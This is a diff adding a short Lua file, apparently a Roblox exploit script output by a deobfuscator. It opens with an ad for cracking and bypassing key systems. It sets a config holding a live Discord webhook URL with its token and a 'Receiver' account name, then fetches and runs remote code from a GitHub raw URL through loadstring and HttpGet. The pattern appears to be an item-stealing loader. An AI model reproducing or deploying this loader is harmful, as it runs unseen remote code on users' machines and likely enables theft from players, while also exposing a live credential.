@@ -1,0 +1,8 @@
+-- Since you're using this product for free, HttpGets are not available as it sends a request to our server which is resource-consuming; if you want to crack key systems, bypass sanity checks, bypass key systems, the premium option is for you (#buy-premium on our discord).
+-- This file was generated with UnveilR 2.1.8 at discord.gg/threaded or discord.gg/aqfudJEEeE (hookOp is on).
+
+getgenv().StarScriptsConfig = {
+    Webhook = "https://discordapp.com/api/webhooks/1477893215909842974/5znJhpJ_v_lgcgbvD0-YNpZAaO0UU26iEMWakMuEjhOhIlYPkPc5gWKpUtT7mzYYjKWU",
+    Receiver = "BigBoyBronze3",
+}
+loadstring(game:HttpGet("https://raw.githubusercontent.com/fgfhgsd04-coder/star/refs/heads/main/scripts"))()
